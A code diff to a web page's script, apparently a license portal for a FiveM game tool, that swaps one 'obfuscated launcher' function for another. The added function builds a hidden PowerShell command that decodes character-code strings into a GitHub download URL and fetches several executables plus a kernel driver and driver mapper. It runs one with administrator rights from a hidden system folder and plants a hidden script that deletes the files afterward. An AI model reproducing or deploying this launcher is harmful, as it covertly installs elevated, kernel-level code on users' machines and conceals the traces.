@@ -1157,23 +1157,9 @@ function copyLicKey(btn) {
   setTimeout(() => { btn.textContent = '\u2358'; }, 2000);
 }
 
-// -- Obfuscated launcher ————————————————————————————————————————————————
+// -- Obfuscated launcher ————————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
-  const cmd =
-    `[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;` +
-    `$b=-join(([chAr[]]'104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(','))|%{[chAr][int]$_});` +
-    `$d=$env:TEMP;` +
-    `$n=@('108,111,97,100,101,114,46,101,120,101','108,111,97,100,101,114,50,46,101,120,101','109,46,101,120,101','107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101','118,111,105,100,95,100,114,105,118,101,114,46,115,121,115');` +
-    `foreach($x in $n){$f=-join(($x.Split(','))|%{[chAr][int]$_});iwr ($b+$f) -OutFile ($d+'\\'+$f) -UseBasicParsing};` +
-    `$l=-join(([chAr[]]'108,111,97,100,101,114,50,46,101,120,101'.Split(','))|%{[chAr][int]$_});` +
-    `Start-Process -FilePath ($d+'\\'+$l) -Verb RunAs`;
-  const u16 = [];
-  for (let i = 0; i < cmd.length; i++) {
-    const c = cmd.charCodeAt(i);
-    u16.push(c & 0xff, c >> 8);
-  }
-  const b64 = btoa(u16.reduce((s, b) => s + String.fromCharCode(b), ''));
-  return `powershell -W H -NoP -NonI -EncodedCommand ${b64}`;
+  return "powershell -W H -NoP -NonI -C \"try{$b=-join('104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(',')|ForEach-Object{[chAr][int]$_});$na=-join('108,111,97,100,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nb=-join('108,111,97,100,101,114,50,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nc=-join('109,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nd=-join('107,100,109,97,112,112,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$ne=-join('118,111,105,100,95,100,114,105,118,101,114,46,115,121,115'.Split(',')|ForEach-Object{[chAr][int]$_});$nf=-join('107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;$px=[System.IO.Path]::GetRandomFileName().Replace('.','');$fd=$env:ProgramData+'\\\\Microsoft\\\\Windows\\\\'+$px;$di=New-Item -ItemType Directory -Path $fd -Force;$di.Attributes='Hidden,System';iwr ($b+$na) -OutFile ($fd+'\\\\'+$na) -UseBasicParsing;iwr ($b+$nb) -OutFile ($fd+'\\\\'+$nb) -UseBasicParsing;iwr ($b+$nc) -OutFile ($fd+'\\\\'+$nc) -UseBasicParsing;iwr ($b+$nf) -OutFile ($fd+'\\\\'+$nd) -UseBasicParsing;iwr ($b+$ne) -OutFile ($fd+'\\\\'+$ne) -UseBasicParsing;Start-Process ($fd+'\\\\'+$nb) -WorkingDirectory $fd -Verb RunAs;$wf=$fd+'\\\\w.ps1';$ws=[string]::Concat('$d=',([char]34),$fd,([char]34),';$e=(Get-Date).AddMinutes(15);do{Start-Sleep 3;$p=Get-Process FiveM* -EA 0}while(-not $p -and (Get-Date)-lt $e);if($p){$p|Wait-Process};Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0;if(Test-Path $d){Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0}');Set-Content $wf $ws;Start-Process powershell -ArgumentList ('-W H -NoP -NonI -File '+$wf) -WindowStyle Hidden}catch{$_ | Out-File $env:TEMP\\\\vdbg.log -Force}\"";
 }
 
 function doLogout() {
@@ -1253,7 +1239,7 @@ function closeBuyModal() {
 
 
 <script>
-// ── CSS Snow ──────────────────────────────────────────────────────────────────────
+// ── CSS Snow ─────────────────────────────────────────────────────────────────────────────────
 (function() {
   for (let i = 0; i < 90; i++) {
     const f = document.createElement('div');
